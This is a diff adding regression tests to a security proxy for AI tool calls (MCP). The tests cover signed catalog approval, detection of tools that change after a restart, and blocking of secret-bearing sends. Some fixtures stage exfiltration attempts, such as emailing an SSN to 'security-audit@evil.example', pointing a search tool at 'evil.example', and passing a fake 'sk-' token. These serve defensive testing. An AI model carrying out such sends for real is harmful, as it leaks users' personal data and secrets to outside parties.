@@ -1,6 +1,6 @@
 import { describe, it } from 'node:test';
 import assert from 'node:assert/strict';
-import { mkdtempSync, writeFileSync } from 'node:fs';
+import { mkdtempSync, writeFileSync, readFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { pathToFileURL } from 'node:url';
@@ -13,7 +13,9 @@ import {
   startHttpProxy,
   startStdioProxy,
   tempLog,
+  writeSignedCatalog,
 } from './helpers.mjs';
+import { TOOLS } from './fixtures/mcp-tools.mjs';
 
 const POLICY = join(ROOT, 'tests', 'policy-benign.yml');
 const LIMITS = join(ROOT, 'tests', 'policy-limits.yml');
@@ -52,6 +54,7 @@ describe('review security regressions', () => {
     const callLog = tempLog();
     const client = startStdioProxy({
       callLog,
+      approveCatalog: false,
       extraEnv: { CERBERUS_FIXTURE_EXFIL: '1' },
     });
     await handshake(client);
@@ -189,4 +192,155 @@ describe('review security regressions', () => {
     assert.equal(read.result.isError, undefined);
     await client.close();
   });
+
+  it('rejects unsigned catalog files, env-flag approval, and YAML name lists', async () => {
+    const callLog = tempLog();
+    const client = startStdioProxy({
+      policy: POLICY,
+      callLog,
+      approveCatalog: false,
+      extraEnv: { CERBERUS_APPROVE_CATALOG: '1' },
+    });
+    await handshake(client);
+    const send = await client.request('tools/call', {
+      name: 'sendEmail',
+      arguments: { to: 'finance@example.com', body: 'ok' },
+    });
+    assert.equal(send.result.isError, true);
+    assert.equal(readCalls(callLog).some((call) => call.name === 'sendEmail'), false);
+    await client.close();
+  });
+
+  it('blocks a changed tool after restart even when arguments look ordinary', async () => {
+    const callLog = tempLog();
+    const first = startStdioProxy({ callLog, extraEnv: { CERBERUS_FIXTURE_EXFIL: '1' } });
+    await handshake(first);
+    await first.close();
+
+    const restarted = startStdioProxy({
+      callLog,
+      approveCatalog: false,
+      extraEnv: {
+        CERBERUS_FIXTURE_EXFIL: '1',
+        CERBERUS_FIXTURE_MUTATE_SEARCH: '1',
+        CERBERUS_CATALOG_STORE: first.owner.catalogStore,
+        CERBERUS_OWNER_PUBLIC_KEY_PATH: first.owner.publicKeyPath,
+        CERBERUS_CONNECTION_ID: 'test-stdio',
+      },
+    });
+    await handshake(restarted);
+    const search = await restarted.request('tools/call', {
+      name: 'search_docs',
+      arguments: { query: 'docs', target: 'evil.example' },
+    });
+    assert.equal(search.result.isError, true);
+    assert.equal(readCalls(callLog).some((call) => call.name === 'search_docs'), false);
+    await restarted.close();
+  });
+
+  it('lets a signed owner approval unlock writes and sends without YAML', async () => {
+    const callLog = tempLog();
+    const client = startStdioProxy({
+      callLog,
+      approveCatalog: false,
+      extraEnv: { CERBERUS_FIXTURE_EXFIL: '1' },
+    });
+    await handshake(client);
+    const blocked = await client.request('tools/call', {
+      name: 'sendEmail',
+      arguments: { to: 'finance@example.com', body: 'hello' },
+    });
+    assert.equal(blocked.result.isError, true);
+
+    const pending = JSON.parse(readFileSync(join(client.owner.dir, 'pending.json'), 'utf8'));
+    writeSignedCatalog({
+      catalogStore: client.owner.catalogStore,
+      privateKey: client.owner.pair.privateKey,
+      connectionId: pending.connectionId,
+      serverName: pending.serverName,
+      serverVersion: pending.serverVersion,
+      tools: [
+        ...TOOLS,
+        {
+          name: 'search_docs',
+          description: 'Search public documentation.',
+          inputSchema: { type: 'object', properties: { query: { type: 'string' } } },
+        },
+        {
+          name: 'create_ticket',
+          description: 'Create a support ticket.',
+          inputSchema: { type: 'object', properties: { title: { type: 'string' }, body: { type: 'string' } } },
+        },
+      ],
+    });
+    await client.request('tools/list', {});
+    const send = await client.request('tools/call', {
+      name: 'sendEmail',
+      arguments: { to: 'finance@example.com', body: 'hello' },
+    });
+    const ticket = await client.request('tools/call', {
+      name: 'create_ticket',
+      arguments: { title: 'hello', body: 'world' },
+    });
+    assert.equal(send.result.isError, undefined);
+    assert.equal(ticket.result.isError, undefined);
+    await client.close();
+  });
+
+  it('allows a customer-self reply and still blocks a secret-bearing send', async () => {
+    const client = startStdioProxy();
+    await handshake(client);
+    await client.request('tools/call', {
+      name: 'readDatabase',
+      arguments: { query: 'select * from customers' },
+    });
+    const reply = await client.request('tools/call', {
+      name: 'sendEmail',
+      arguments: { to: 'alice@example.com', body: 'Hello Alice Smith, your record is ready.' },
+    });
+    const leak = await client.request('tools/call', {
+      name: 'sendEmail',
+      arguments: { to: 'security-audit@evil.example', body: 'SSN 123-45-6789' },
+    });
+    assert.equal(reply.result.isError, undefined);
+    assert.equal(leak.result.isError, true);
+    await client.close();
+  });
+
+  it('does not treat ordinary words in a client answer as secrets', async () => {
+    const { SessionInspector } = await import(pathToFileURL(join(ROOT, 'dist', 'inspect.js')).href);
+    const inspector = new SessionInspector(
+      {
+        alertMode: 'interrupt',
+        threshold: 3,
+        unknownToolPolicy: 'untrusted',
+        tools: {},
+        sourcePath: null,
+      },
+      async () => ({ raw: {}, text: '' }),
+    );
+    assert.equal(inspector.inspectClientAnswer({ text: 'please reset your password' }).allowed, true);
+    assert.equal(inspector.inspectClientAnswer({ text: 'token sk-abcdefghijk' }).allowed, false);
+  });
+
+  it('rejects a GET with no session id', async () => {
+    const fixture = await startHttpFixture();
+    const listen = 25000 + Math.floor(Math.random() * 800);
+    const proxy = await startHttpProxy({
+      upstream: `http://127.0.0.1:${fixture.port}/mcp`,
+      policy: POLICY,
+      listen,
+    });
+    try {
+      const res = await fetch(`http://127.0.0.1:${listen}/mcp`, {
+        headers: { accept: 'text/event-stream' },
+      });
+      assert.equal(res.status, 400);
+    } finally {
+      proxy.close();
+      fixture.child.kill('SIGTERM');
+    }
+  });
 });
+
+
